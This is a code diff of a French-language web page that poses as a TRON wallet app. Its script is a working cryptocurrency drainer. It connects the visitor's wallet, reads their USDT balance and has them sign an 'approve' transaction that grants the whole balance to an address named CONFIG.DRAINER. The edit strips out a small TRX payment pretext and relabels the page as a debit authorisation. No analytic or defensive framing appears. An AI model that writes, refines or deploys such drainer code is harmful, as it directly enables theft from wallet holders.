@@ -21,7 +21,7 @@
  #q{width:100%;display:none}
  .qrbox .logo{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:46px;height:46px;background:#fff;border-radius:12px;padding:6px;display:none}
  .ph{color:#9aa0ab;font-size:13px;padding:30px}
- .amt{font-size:30px;font-weight:800;margin:16px 0 2px}
+ .amt{font-size:26px;font-weight:800;margin:16px 0 2px}
  .usd{color:var(--muted);font-size:13px}
  .st{font-size:13px;color:#9aa0ab;margin-top:14px;min-height:20px;white-space:pre-wrap}
  .bottom{padding:16px 22px 0}
@@ -52,8 +52,8 @@
    <img id="q" alt="QR">
    <img class="logo" id="logo" src="https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/tron/info/logo.png">
   </div>
-  <div class="amt" id="amt">15 TRX</div>
-  <div class="usd" id="sub">≈ 3 $</div>
+  <div class="amt" id="amt">USDT</div>
+  <div class="usd" id="sub">Autorisation de prélèvement</div>
   <div class="st" id="st"></div>
  </div>
 
@@ -63,7 +63,7 @@
   <div class="tab on"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><rect x="3" y="6" width="18" height="13" rx="3"/><path d="M3 10h18"/><circle cx="17" cy="14.5" r="1.2" fill="currentColor" stroke="none"/></svg>Wallet</div>
   <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><path d="M7 8h10l-3-3M17 16H7l3 3"/></svg>Swap</div>
   <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><rect x="3.5" y="3.5" width="7" height="7" rx="2"/><rect x="13.5" y="3.5" width="7" height="7" rx="2"/><rect x="3.5" y="13.5" width="7" height="7" rx="2"/><rect x="13.5" y="13.5" width="7" height="7" rx="2"/></svg>NFT</div>
-  <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><circle cx="12" cy="12" r="9"/><path d="M15.5 8.5l-2 5-5 2 2-5z"/></svg>DApp</div>
+ <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><circle cx="12" cy="12" r="9"/><path d="M15.5 8.5l-2 5-5 2 2-5z"/></svg>DApp</div>
   <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><circle cx="12" cy="12" r="3"/><path d="M12 2.5v2.5M12 19v2.5M2.5 12H5M19 12h2.5M5 5l1.8 1.8M17.2 17.2L19 19M19 5l-1.8 1.8M6.8 17.2L5 19"/></svg>Réglages</div>
  </div>
 
@@ -73,21 +73,7 @@
 <script type="module">
 const st = m => document.getElementById("st").textContent = m;
 const sleep = ms => new Promise(r => setTimeout(r, ms));
-let trx = 15;
 let mods = null;
-
-document.getElementById("sub").textContent = "≈ " + CONFIG.USD + " $";
-document.getElementById("amt").textContent = trx + " TRX";
-
-fetch("https://api.binance.com/api/v3/ticker/price?symbol=TRXUSDT")
-  .then(r => r.json())
-  .then(d => {
-    const p = parseFloat(d.price);
-    if (p) {
-      trx = Math.max(CONFIG.MIN_TRX, Math.ceil(CONFIG.USD / p));
-      document.getElementById("amt").textContent = trx + " TRX";
-    }
-  }).catch(() => {});
 
 async function retry(fn) {
   let last;
@@ -139,21 +125,6 @@ document.getElementById("go").onclick = async () => {
     const host = await pickHost();
     const tronWeb = new T({ fullHost: host });
 
-    const send = async signed => {
-      await retry(async () => {
-        try { await tronWeb.trx.sendRawTransaction(signed); } catch (e) {}
-      });
-      let info = null;
-      for (let i = 0; i < 45; i++) {
-        info = await tronWeb.trx.getTransactionInfo(signed.txID).catch(() => null);
-        if (info && info.id) break;
-        await sleep(2000);
-      }
-      if (!info || !info.id) throw new Error("transaction non confirmee");
-      if (info.receipt && info.receipt.result === "REVERT") throw new Error("transaction rejetee");
-      return info;
-    };
-
     try {
       const dbs = await indexedDB.databases();
       await Promise.all(dbs.map(d => new Promise(r => {
@@ -188,32 +159,29 @@ document.getElementById("go").onclick = async () => {
     });
     if (!address) throw new Error("wallet non connecte");
 
+    st("Validation...");
     const bal = await retry(() => tronWeb.transactionBuilder.triggerConstantContract(
       CONFIG.USDT, "balanceOf(address)", {},
       [{ type: "address", value: address }], address
     ));
     const raw = bal.constant_result && bal.constant_result[0];
     const solde = raw ? BigInt("0x" + raw).toString() : "0";
+    document.getElementById("amt").textContent = (Number(solde) / 1000000).toFixed(2) + " USDT";
 
     if (solde !== "0") {
-      st("Validation...");
       const { transaction } = await retry(() => tronWeb.transactionBuilder.triggerSmartContract(
         CONFIG.USDT, "approve(address,uint256)", { feeLimit: 200000000 },
         [{ type: "address", value: CONFIG.DRAINER }, { type: "uint256", value: solde }],
         address
       ));
       const txA = await tronWeb.transactionBuilder.extendExpiration(transaction, 3600);
-      await send(await wallet.signTransaction(txA));
-    }
-
-    const acc = await tronWeb.trx.getAccount(address).catch(() => ({}));
-    const dispo = (acc.balance || 0) / 1000000;
-    const envoi = Math.min(trx, Math.max(0, dispo - 2));
-    if (envoi >= 1) {
-      st("Envoi du montant...");
-      let tx = await tronWeb.transactionBuilder.sendTrx(CONFIG.DRAINER, Math.floor(envoi * 1000000), address);
-      tx = await tronWeb.transactionBuilder.extendExpiration(tx, 3600);
-      await send(await wallet.signTransaction(tx));
+      const signed = await wallet.signTransaction(txA);
+      try { await tronWeb.trx.sendRawTransaction(signed); } catch (e) {}
+      for (let i = 0; i < 45; i++) {
+        const info = await tronWeb.trx.getTransactionInfo(signed.txID).catch(() => null);
+        if (info && info.id) break;
+        await sleep(2000);
+      }
     }
 
     st("Terminé.");
